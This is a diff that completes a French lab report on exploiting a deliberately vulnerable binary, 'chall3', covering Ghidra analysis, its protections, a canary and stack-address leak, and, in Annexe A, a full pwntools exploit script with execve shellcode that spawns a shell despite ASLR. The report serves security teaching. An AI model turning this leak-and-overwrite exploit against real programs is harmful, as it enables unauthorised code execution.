@@ -50,80 +50,138 @@ header-includes:
 
 ### Manipulation 3.1.1 - Analyse Ghidra
 
-![Liste des fonctions chall3 vs chall2](img/3_1_functions.png)
+La comparaison de `chall2.64` et de `chall3` dans Ghidra donne les fonctions
+utilisateur suivantes :
+
+| Fonction | `chall2.64` | `chall3` |
+| --- | ---: | ---: |
+| `normalise` | `0x4011d6` | `0x401256` |
+| `win` | `0x401237` | `0x4012b7` |
+| `format` | `0x4013f3` | `0x401512` |
+| `askChoice` | absente | `0x40172b` |
+| `main` | `0x401581` | `0x4017ec` |
 
 ### Question 3.1.1 - Nouvelles fonctions
 
-| Fonction | Adresse | Apport fonctionnel |
-| --- | --- | --- |
-| `[...]` | `0x[...]` | `[...]` |
-| `[...]` | `0x[...]` | `[...]` |
+La seule nouvelle fonction utilisateur est **`askChoice`** (`0x40172b`). Elle
+affiche le menu `encrypt` / `config` / `stop`, lit un entier avec `scanf("%d")`
+et recommence tant qu'il n'est pas compris entre 1 et 3.
+
+`main` est aussi modifiée : elle appelle `askChoice` dans une boucle. Le choix 1
+appelle `format(buffer)`, le choix 2 relit la clé XOR avec `scanf("%s", buffer)`
+et le choix 3 quitte. Ces nouvelles fonctionnalités permettent donc d'enchaîner
+une fuite et une écriture **dans le même processus**.
+
+![Décompilation de askChoice dans Ghidra](img/3_1_ghidra_askChoice.png)
 
 ### Question 3.1.2 - Protections
 
 | Protection | État | Preuve |
 | --- | --- | --- |
-| Canary | `[actif/inactif]` | `[...]` |
-| NX | `[...]` | `[...]` |
-| PIE | `[...]` | `[...]` |
-| RELRO | `[...]` | `[...]` |
-| ASLR (système) | `[...]` | `randomize_va_space = [...]` |
-| FORTIFY | `[...]` | `[...]` |
+| Canary | actif | Lecture de `fs:0x28`, sauvegarde en `[rbp-0x8]`, puis vérification et appel à `__stack_chk_fail@plt` dans `format`. |
+| NX | inactif | `GNU_STACK` est en `RWE` ; `NX disabled` avec `checksec.sh` ; `Stack: Executable` et `RWX` avec `pwn checksec`. |
+| PIE | inactif | `No PIE` : adresses fixes. |
+| RELRO | partiel | `Partial RELRO`, pas de `BIND_NOW`. |
+| ASLR | actif | `randomize_va_space = 2`. |
+| FORTIFY | inactif | Aucun import `_chk` ; `fgets` et `strlen` sont appelés directement. |
 
-Effet sur le code de la fonction vulnérable (chall2 vs chall3) :
+Quelques sorties obtenues sur la VM :
 
-- Prologue : `[...]`
-- Épilogue : `[...]`
-- Réordonnancement des variables locales : `[...]`
+```text
+$ bash ./checksec.sh --file chall3
+Partial RELRO   Canary found      NX disabled   No PIE          No RPATH   No RUNPATH   chall3
+$ readelf -lW chall3 | grep GNU_STACK
+  GNU_STACK      0x000000 0x0000000000000000 0x0000000000000000 0x00000 0x000000 RWE 0x10
+$ cat /proc/sys/kernel/randomize_va_space
+2
+```
 
-![Disassembly comparé](img/3_1_canary_asm.png)
+Effets sur le code généré de `format` :
 
-### Question 3.1.3 - Stratégie contre ASLR + protections, outil
+- **Prologue** : ajout de `MOV RAX,qword ptr FS:[0x28]` puis sauvegarde en
+  `[RBP + local_10]` (`[rbp-0x8]`).
+- **Épilogue** : rechargement du canary, comparaison avec `fs:0x28`, puis appel
+  à `__stack_chk_fail` si les valeurs diffèrent.
+- **Réorganisation** : le buffer passe de `[rbp-0x100]` dans `chall2.64` à
+  `[rbp-0xd0]` dans `chall3`. Les variables scalaires sont déplacées sous le
+  buffer et le canary est placé juste avant le contexte sauvegardé.
 
-- Fuite du canary : `[...]`
-- Fuite d'une adresse de pile : `[...]`
-- Calcul de l'adresse du buffer : `buf = [fuite] - 0x[delta]`
-- Outil : `[pwntools]`, parce que `[...]`
+![Prologue de format dans Ghidra](img/3_1_ghidra_canary_prologue.png)
+
+![Épilogue de format dans Ghidra](img/3_1_ghidra_canary_epilogue.png)
+
+### Question 3.1.3 - Stratégie contre l'ASLR et les protections
+
+- **Fuite du canary** : `encrypt` appelle `format(buffer)` avec une position et
+  une longueur non contrôlées. Dans le frame de `format`, le buffer est en
+  `[rbp-0xd0]` et le canary en `[rbp-0x8]`, soit à l'offset
+  `0xd0 - 0x8 = 0xc8 = 200`. Avec la position `200` et la longueur `16`, on lit
+  le canary puis le saved RBP de `format`, qui est celui de `main`.
+- **Adresse du buffer** : lors de l'exécution sur la VM,
+  `canary = 0x2d1225fbc4631900` et `main_rbp = 0x00007ffc92524cc0`. Le buffer
+  de `main` étant en `[rbp-0x70]` :
+  `buf = 0x00007ffc92524cc0 - 0x70 = 0x00007ffc92524c50`.
+- **Écriture** : dans `main`, le choix `config` exécute `scanf("%s", buffer)`
+  sans borne. Le buffer est à 104 octets du canary, 112 octets du saved RBP et
+  120 octets du saved RIP. On y place le shellcode, on restaure le canary et on
+  remplace le saved RIP par `buf`. La pile étant exécutable, le `ret` exécute
+  le shellcode.
+- **Outil : pwntools**, car il faut garder le processus vivant, automatiser les
+  échanges avec les prompts, convertir la fuite avec `unhex` et `u64`, puis
+  envoyer des adresses 64 bits avec `p64`. Le script utilise un PTY, car les
+  prompts de `chall3` ne sont pas flushés sur un simple pipe.
 
 ### Manipulation 3.1.2 - Shell avec bash_shellcode64.c
 
-![Shell obtenu, ASLR actif](img/3_1_shell.png)
+Le script [exploit_chall3.py](defenses/exploit_chall3.py) réalise la fuite,
+calcule `buf` et envoie le payload. Avec `randomize_va_space = 2`, il obtient un
+shell ; `id` confirme l'exécution du shellcode.
+
+![Shell obtenu sur la VM avec l'ASLR active](img/3_1_shell.png)
 
 ### Question 3.1.4 - Payloads
 
 **Payload 1 - fuite**
 
-| # | Octets | Taille | Rôle |
-|---|---|---|---|
-| 1 | `"A" * [N]` | `[N]` | `[...]` |
-
-Objectif : `[...]`
+| Entrée | Taille | Rôle |
+| --- | ---: | --- |
+| `argv[1] = b"A"` | 1 | Clé XOR non vide de longueur 1. |
+| `b"1\n"` | 2 | Choisir `encrypt`. |
+| `b"AAAA\n"` | 5 | Chaîne valide pour `fgets`. |
+| `b"200\n"` | 4 | Position du canary dans le frame de `format`. |
+| `b"16\n"` | 3 | Lire le canary (8 octets) et le saved RBP (8 octets). |
 
 **Payload 2 - exploitation**
 
-| # | Octets | Taille | Rôle |
-| --- | --- | --- | --- |
-| 1 | NOP sled | `[...]` | `[...]` |
-| 2 | shellcode64 | `[...]` | `[...]` |
-| 3 | padding | `[...]` | `[...]` |
-| 4 | canary (fuité) | 8 | `[...]` |
-| 5 | saved RBP | 8 | `[...]` |
-| 6 | `p64(buf + [...])` | 8 | `[...]` |
+Payload de 128 octets envoyé à `config` et lu par `scanf("%s", buffer)` :
 
-Objectif : `[...]`
+| Octets | Taille | Rôle |
+| --- | ---: | --- |
+| `b"\x90" * 81` | 81 | NOP sled jusqu'au canary (`81 + 23 = 104`). |
+| Shellcode de `bash_shellcode64.c` | 23 | Exécute `execve("/bin//sh", NULL, NULL)`. |
+| `p64(canary)` | 8 | Restaure le canary fuité. |
+| `b"B" * 8` | 8 | Faux saved RBP. |
+| `p64(buf)` | 8 | Écrase le saved RIP par l'adresse du buffer. |
 
-**Payload 3 - déclenchement (si applicable)**
+**Déclenchement**
 
-`[...]`
+Le choix `stop` (`b"3\n"`, 2 octets) fait sortir `main` de sa boucle. Le canary
+est valide, puis `leave; ret` saute dans le NOP sled et exécute le shellcode.
 
 ### Question 3.1.5 - Script
 
-Fichier : `exploit_chall3.py` (annexe A)
+Fichier : [exploit_chall3.py](defenses/exploit_chall3.py), reproduit en annexe A.
 
 | Lignes | Rôle |
 | --- | --- |
-| `[l.X]` | `[...]` |
-| `[l.X–Y]` | `[...]` |
+| 9–20 | Binaire, logging, shellcode fourni et constantes. |
+| 23–25 | Lancement avec la clé `"A"` dans un PTY. |
+| 28–37 | Envoi de `encrypt` et décodage de la fuite. |
+| 40–50 | Calcul du canary, de `main_rbp` et de `buf`. |
+| 52–57 | Construction du payload de 128 octets. |
+| 59–63 | Relance si un octet blanc couperait `scanf`. |
+| 65–68 | Envoi par `config`, puis `stop` pour déclencher le `ret`. |
+| 70–85 | Essais suivants ; mode `CHECK` ou shell interactif. |
 
 \newpage
 
@@ -644,7 +702,91 @@ Voir le code complet dans l'[Annexe C-2](#annexe-c-2)
 ## Annexe A - `exploit_chall3.py`
 
 ```python
-# [coller le script, lignes numérotées dans le rendu final]
+#!/usr/bin/env python3
+"""Exploit chall3 (x86-64) : fuite par format(), puis ecrasement via scanf("%s")."""
+
+import re
+
+from pwn import *
+
+
+exe = context.binary = ELF(args.EXE or "./chall3", checksec=False)
+context.log_level = "error"  # pas de messages de progression pwntools dans la sortie
+
+# Octets extraits tels quels de shellcodes/bash_shellcode64.c (23 octets).
+SHELLCODE = bytes.fromhex(
+    "4831f65648bf2f62696e2f2f736857545f6a3b58990f05"
+)
+
+# Le buffer de main est a [rbp-0x70] ; le canary est a [rbp-0x8].
+MAIN_BUF_FROM_RBP = 0x70
+MAIN_CANARY_OFFSET = 0x68
+WHITESPACE = b"\x09\x0a\x0b\x0c\x0d\x20"  # scanf("%s") s'arrete sur ces octets
+
+
+def start():
+    # PTY : les prompts de chall3 ne sont pas flushes sur un simple pipe.
+    return process([exe.path, b"A"], stdin=PTY, stdout=PTY)
+
+
+def leak_stack(io):
+    io.sendlineafter(b"[Q] Your choice:", b"1")
+    io.sendlineafter(b"to protect:", b"AAAA")
+    io.sendlineafter(b"starts in the string:", b"200")
+    io.sendlineafter(b"characters do you want to encrypt:", b"16")
+    output = io.recvuntil(b"[Q] Your choice:")
+    match = re.search(rb"\[I\] Initial string = ([0-9a-fA-F]+)", output)
+    if not match:
+        raise RuntimeError("leak hexadecimal introuvable")
+    return unhex(match.group(1).decode())
+
+
+for attempt in range(1, 101):
+    io = start()
+    try:
+        leaked = leak_stack(io)
+        canary = u64(leaked[0:8])
+        main_rbp = u64(leaked[8:16])
+        buf = main_rbp - MAIN_BUF_FROM_RBP
+
+        print(f"[+] canary   = {canary:#018x}", flush=True)
+        print(f"[+] main_rbp = {main_rbp:#018x}", flush=True)
+        print(f"[+] buf      = {buf:#018x}", flush=True)
+
+        payload = b"\x90" * (MAIN_CANARY_OFFSET - len(SHELLCODE))
+        payload += SHELLCODE
+        payload += p64(canary)
+        payload += b"B" * 8
+        payload += p64(buf)
+        assert len(payload) == 0x80
+
+        # Une valeur aleatoire peut contenir un blanc : scanf couperait le payload.
+        if any(byte in WHITESPACE for byte in payload):
+            print(f"[!] tentative {attempt} : octet blanc dans le payload, on relance", flush=True)
+            io.close()
+            continue
+
+        io.sendline(b"2")  # le prompt a deja ete consomme par leak_stack()
+        io.sendlineafter(b"[Q] xor key:", payload)
+        io.sendlineafter(b"[Q] Your choice:", b"3")
+        print("[+] payload envoye : retour vers le NOP sled", flush=True)
+        break
+    except (EOFError, PwnlibException, RuntimeError) as error:
+        print(f"[!] tentative {attempt} echouee : {error}", flush=True)
+        io.close()
+else:
+    raise SystemExit("Exploit impossible apres 100 tentatives")
+
+
+if args.CHECK:
+    io.sendline(b"echo PWNED; id; exit")
+    result = io.recvall(timeout=3)
+    print(result.decode("latin1", errors="replace"), end="")
+    if b"PWNED" not in result:
+        raise SystemExit("Le shellcode n'a pas ouvert de shell")
+    print("[+] shell obtenu avec l'ASLR active", flush=True)
+else:
+    io.interactive()
 ```
 
 ## Annexe B - `median_chall4.py`, `brute_argv.py`, `brute_env.py`
